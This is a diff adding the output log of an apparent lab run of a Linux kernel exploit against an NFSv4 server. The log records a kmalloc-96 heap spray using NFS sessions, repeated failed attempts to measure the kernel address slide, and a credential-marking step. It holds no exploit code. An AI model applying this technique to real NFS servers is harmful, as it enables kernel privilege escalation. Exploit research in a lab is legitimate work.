@@ -1,0 +1,58 @@
+[shim] zf_exploit3 wire parsers replaced with big-endian versions (chain2.d32 is LE); kernel-struct reads keep d32
+   0.13s [*] tf2_endgame2 host=10.0.3.50:2049 mode=slideonly kc=False boot=s1rH2 jsonl=/home/lab/nfs2root/experiments/tf2_s1rH2.jsonl retries=1
+   0.13s [J] {"boot": "s1rH2", "gids": 0, "host": "tf2m", "kind": "mark_cred", "mode": "slideonly", "t": 0.128, "uid": "0xffffffff"}
+   0.13s [J] {"anchor": "0x60", "attempt": 0, "boot": "s1rH2", "cmd": "/srv/nfs/shared/x", "fill": 512, "guard": true, "host": "10.0.3.50", "kc": false, "kind": "env", "mode": "slideonly", "page_offset_base": null, "port": 2049, "proof": "/srv/nfs/shared/p", "retries": 1, "sac": true, "slide_truth": null, "t": 0.133, "text": null, "vmemmap_base": null}
+   0.14s    0.0s [P0] clientid=9cfd0b6b28e668dc carrier=9cfd0b6b28e668dc0100000000000000 cached=100 maxreqs=4 RECLAIM_COMPLETE=0 fh=01000701e905020000000000f8e0ee1594e18f650000000000000000ea050200b20f816c -- OPEN is gated on the grace period and retried after the hunts
+   0.20s    0.1s [F] kmalloc-96 fill: 512 x 42-slot session(s) in 0.06s (512 filler session(s) live) -- before the S1 slide-rate victims
+   0.24s [J] {"boot": "s1rH2", "k": 0, "kind": "s1_filler", "made": 160, "mode": "slideonly", "t": 0.241, "total": 160}
+   0.24s [J] {"boot": "s1rH2", "k": 0, "kind": "slide_victim", "mode": "slideonly", "t": 0.241, "why": "[Errno 32] Broken pipe"}
+   0.26s [J] {"accept": false, "boot": "s1rH2", "k": 0, "kind": "slide_rate", "mode": "slideonly", "slide": null, "t": 0.06, "truth": null}
+   0.26s    0.1s [G] guard CREATE failed ([Errno 32] Broken pipe): continuing
+   0.26s    0.1s [S] sacrifice CREATE failed ([Errno 32] Broken pipe): continuing without it
+   0.26s [J] {"boot": "s1rH2", "k": 1, "kind": "slide_victim", "mode": "slideonly", "t": 0.263, "why": "[Errno 32] Broken pipe"}
+   0.27s [J] {"accept": false, "boot": "s1rH2", "k": 1, "kind": "slide_rate", "mode": "slideonly", "slide": null, "t": 0.07, "truth": null}
+   0.27s    0.1s [G] guard CREATE failed ([Errno 32] Broken pipe): continuing
+   0.27s    0.1s [S] sacrifice CREATE failed ([Errno 32] Broken pipe): continuing without it
+   0.27s [J] {"boot": "s1rH2", "k": 2, "kind": "slide_victim", "mode": "slideonly", "t": 0.271, "why": "[Errno 32] Broken pipe"}
+   0.28s [J] {"accept": false, "boot": "s1rH2", "k": 2, "kind": "slide_rate", "mode": "slideonly", "slide": null, "t": 0.08, "truth": null}
+   0.28s    0.2s [G] guard CREATE failed ([Errno 32] Broken pipe): continuing
+   0.28s    0.2s [S] sacrifice CREATE failed ([Errno 32] Broken pipe): continuing without it
+   0.28s [J] {"boot": "s1rH2", "k": 3, "kind": "slide_victim", "mode": "slideonly", "t": 0.284, "why": "[Errno 32] Broken pipe"}
+   0.29s [J] {"accept": false, "boot": "s1rH2", "k": 3, "kind": "slide_rate", "mode": "slideonly", "slide": null, "t": 0.09, "truth": null}
+   0.29s    0.2s [G] guard CREATE failed ([Errno 32] Broken pipe): continuing
+   0.29s    0.2s [S] sacrifice CREATE failed ([Errno 32] Broken pipe): continuing without it
+   0.29s [J] {"boot": "s1rH2", "k": 4, "kind": "slide_victim", "mode": "slideonly", "t": 0.293, "why": "[Errno 32] Broken pipe"}
+   0.30s [J] {"accept": false, "boot": "s1rH2", "k": 4, "kind": "slide_rate", "mode": "slideonly", "slide": null, "t": 0.1, "truth": null}
+   0.30s    0.2s [G] guard CREATE failed ([Errno 32] Broken pipe): continuing
+   0.30s    0.2s [S] sacrifice CREATE failed ([Errno 32] Broken pipe): continuing without it
+   0.30s [J] {"boot": "s1rH2", "k": 5, "kind": "slide_victim", "mode": "slideonly", "t": 0.304, "why": "[Errno 32] Broken pipe"}
+   0.31s [J] {"accept": false, "boot": "s1rH2", "k": 5, "kind": "slide_rate", "mode": "slideonly", "slide": null, "t": 0.11, "truth": null}
+   0.32s    0.2s [G] guard CREATE failed ([Errno 32] Broken pipe): continuing
+   0.32s    0.2s [S] sacrifice CREATE failed ([Errno 32] Broken pipe): continuing without it
+   0.32s [J] {"boot": "s1rH2", "k": 6, "kind": "slide_victim", "mode": "slideonly", "t": 0.316, "why": "[Errno 32] Broken pipe"}
+   0.32s [J] {"accept": false, "boot": "s1rH2", "k": 6, "kind": "slide_rate", "mode": "slideonly", "slide": null, "t": 0.12, "truth": null}
+   0.33s    0.2s [G] guard CREATE failed ([Errno 32] Broken pipe): continuing
+   0.33s    0.2s [S] sacrifice CREATE failed ([Errno 32] Broken pipe): continuing without it
+   0.33s [J] {"boot": "s1rH2", "k": 7, "kind": "slide_victim", "mode": "slideonly", "t": 0.332, "why": "[Errno 32] Broken pipe"}
+   0.34s [J] {"accept": false, "boot": "s1rH2", "k": 7, "kind": "slide_rate", "mode": "slideonly", "slide": null, "t": 0.14, "truth": null}
+   0.35s    0.2s [G] guard CREATE failed ([Errno 32] Broken pipe): continuing
+   0.35s    0.2s [S] sacrifice CREATE failed ([Errno 32] Broken pipe): continuing without it
+   0.35s [J] {"boot": "s1rH2", "k": 8, "kind": "slide_victim", "mode": "slideonly", "t": 0.349, "why": "[Errno 32] Broken pipe"}
+   0.36s [J] {"accept": false, "boot": "s1rH2", "k": 8, "kind": "slide_rate", "mode": "slideonly", "slide": null, "t": 0.16, "truth": null}
+   0.36s    0.2s [G] guard CREATE failed ([Errno 32] Broken pipe): continuing
+   0.37s    0.2s [S] sacrifice CREATE failed ([Errno 32] Broken pipe): continuing without it
+   0.37s [J] {"boot": "s1rH2", "k": 9, "kind": "slide_victim", "mode": "slideonly", "t": 0.366, "why": "[Errno 32] Broken pipe"}
+   0.37s [J] {"accept": false, "boot": "s1rH2", "k": 9, "kind": "slide_rate", "mode": "slideonly", "slide": null, "t": 0.17, "truth": null}
+   0.38s    0.3s [G] guard CREATE failed ([Errno 32] Broken pipe): continuing
+   0.38s    0.3s [S] sacrifice CREATE failed ([Errno 32] Broken pipe): continuing without it
+   0.38s [J] {"boot": "s1rH2", "k": 10, "kind": "slide_victim", "mode": "slideonly", "t": 0.383, "why": "[Errno 32] Broken pipe"}
+   0.39s [J] {"accept": false, "boot": "s1rH2", "k": 10, "kind": "slide_rate", "mode": "slideonly", "slide": null, "t": 0.19, "truth": null}
+   0.40s    0.3s [G] guard CREATE failed ([Errno 32] Broken pipe): continuing
+   0.40s    0.3s [S] sacrifice CREATE failed ([Errno 32] Broken pipe): continuing without it
+   0.40s [J] {"boot": "s1rH2", "k": 11, "kind": "slide_victim", "mode": "slideonly", "t": 0.4, "why": "[Errno 32] Broken pipe"}
+   0.41s [J] {"accept": false, "boot": "s1rH2", "k": 11, "kind": "slide_rate", "mode": "slideonly", "slide": null, "t": 0.21, "truth": null}
+   0.41s [J] {"accept": 0, "boot": "s1rH2", "cfg": {"all": false, "dummy": 0, "filler": 160, "filler_before": 0, "grow": 16, "keep": false, "nconn": 48, "pre": 48, "rounds": 6, "shake": 0, "warm": 48, "warm_prime": false, "warmup": 0}, "false": 0, "kind": "slide_rate_sum", "mode": "slideonly", "n": 12, "rate": 0.0, "seconds": 0.21, "t": 0.408}
+   0.41s [S1] slide rate 0/12 = 0.0% in 0.2s (cfg {'warm': 48, 'nconn': 48, 'pre': 48, 'filler': 160, 'rounds': 6, 'grow': 16})
+   0.41s [J] {"arms": 0, "attempt": 0, "boot": "s1rH2", "kind": "attempt", "marks": 0, "mode": "slideonly", "probes": 0, "rc": 0, "stages": [], "t": 0.409, "triggered": false}
+   0.41s [J] {"arms": 0, "attempts": 1, "boot": "s1rH2", "kind": "done", "march_budget": 256, "marks": 0, "mode": "slideonly", "probes": 0, "rc": 0, "rpc": {"bind_conn": 96, "create_session": 1, "exchange_id": 1, "export_fh": 1, "fill": 512, "guard": 1, "lookup_fh": 1, "prime": 1, "reclaim_complete": 1, "sacrifice": 1, "sacrifice_destroy": 1, "slide00": 1}, "stages": [], "strict_march": true, "t": 0.41, "triggered": false}
+rc=0
